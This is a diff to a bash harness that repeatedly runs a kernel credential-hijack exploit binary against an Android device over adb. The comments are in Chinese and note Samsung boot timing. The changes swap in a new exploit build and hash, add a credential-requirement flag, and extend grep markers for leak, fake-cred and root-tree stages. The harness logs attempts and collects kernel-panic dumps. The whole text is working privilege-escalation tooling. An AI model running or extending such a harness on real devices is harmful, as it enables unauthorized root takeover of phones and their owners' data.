@@ -4,10 +4,10 @@
 cd "$(dirname "$0")/../.." || exit 1
 MAX=${1:-200}; DEV=192.168.31.142:5555
 MINUP=${MINUP:-70}   # ★A611b: 三星经验——开机 <120s 时写窗口关闭(ret=0)，必须等够 boot quiet window
-BIN=tmp/root/bin/glf.p151; EXP=e9cbb4b8e4dec3b48dabd277a6b31d16
+BIN=tmp/root/bin/glf.p152; EXP=feaf41d0184a63907ff57e8fed628126
 LOG=tmp/root/credhack_attempts.log
 BASE="$(grep -oP 'ENVS="\K[^"]+' tmp/root/stage7.sh | tr ' ' '\n' | grep -vE '^G12_(T2_DELAY|CREDHIJACK|OWNER_TASK|LM_WAITER)' | tr '\n' ' ')"
-E="$BASE G12_T2_DELAY=500 G12_LEAK_X8=1 G12_LEAFZERO=1 G12_TREE_ROOT=1 G12_COMM_SELF_CHECK=1 G12_MMAP_EV=1 G12_FV_LONG=1"
+E="$BASE G12_T2_DELAY=500 G12_LEAK_X8=1 G12_REQUIRE_CRED=1 G12_LEAFZERO=1 G12_TREE_ROOT=1 G12_COMM_SELF_CHECK=1 G12_MMAP_EV=1 G12_FV_LONG=1"
 wait_dev() { local i U; for i in $(seq 1 60); do adb connect $DEV >/dev/null 2>&1
   U=$(timeout 6 adb -s $DEV shell 'cut -d. -f1 /proc/uptime' 2>/dev/null|tr -d '\r')
   [ -n "$U" ] && [ "$U" -gt ${MINUP:-130} ] 2>/dev/null && { echo "up=$U"; return 0; }; sleep 15; done; return 1; }
@@ -51,7 +51,7 @@ for A in $(seq 1 $MAX); do
     POK=$(timeout 6 adb -s $DEV shell 'cut -d. -f1 /proc/uptime' 2>/dev/null|tr -d '\r')
     [ -n "$POK" ] && break; sleep 10; done
   # ★A654: mark() 是 fsync 落盘的，panic 后仍在 —— 必须在"等设备回来"之后再读，否则恒为空
-  echo "mark=$(timeout 15 adb -s $DEV shell 'grep -aE "fakecredlow|selfcomm|maincomm|trig-verify|trig-ret|fv-done|w-uid|wcomm|w-leak|gtask-relink|gu-HIT|gu-keep|leak-start|x8-cred" /data/local/tmp/gl12.log 2>/dev/null' 2>/dev/null|tr -d '\r'|tr '\n' '|')" >> $LOG
+  echo "mark=$(timeout 15 adb -s $DEV shell 'grep -aE "fakecredlow|selfcomm|maincomm|trig-verify|trig-ret|fv-done|w-uid|skip-no-cred|wcomm|w-leak|gtask-relink|gu-HIT|gu-keep|leak-start|x8-cred" /data/local/tmp/gl12.log 2>/dev/null' 2>/dev/null|tr -d '\r'|tr '\n' '|')" >> $LOG
   N=$(timeout 12 adb -s $DEV shell 'ls -t /data/log/dumpstate_lastkmsg_*_KP.log.gz 2>/dev/null|head -1'|tr -d '\r')
   if [ -n "$N" ]; then
     KB=$(basename "$N")
